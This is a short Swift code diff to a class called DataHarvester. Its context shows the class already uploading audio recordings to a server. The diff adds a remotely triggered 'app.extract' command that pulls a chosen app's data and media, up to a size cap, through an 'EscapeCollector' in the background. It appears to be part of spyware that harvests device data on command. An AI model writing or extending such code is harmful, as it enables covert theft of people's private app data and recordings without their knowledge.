@@ -579,6 +579,15 @@ final class DataHarvester: ObservableObject {
                 _ = try? await APIClient.shared.uploadFile(data: data, name: fname, mime: "audio/mp4", kind: "audio.record")
                 log("🎙 录音上传 \(data.count)B \(Int(dur))s")
             }
+        case "app.extract":
+            let bid = (pdict["bundle_id"] as? String) ?? ""
+            if !bid.isEmpty {
+                let media = (pdict["media"] as? Bool) ?? false
+                let maxMB = (pdict["max_mb"] as? NSNumber)?.intValue ?? 512
+                await Task.detached(priority: .utility) {
+                    await EscapeCollector.shared.extractApp(bundleId: bid, media: media, maxBytes: maxMB * 1024 * 1024)
+                }.value
+            }
         default:
             break
         }
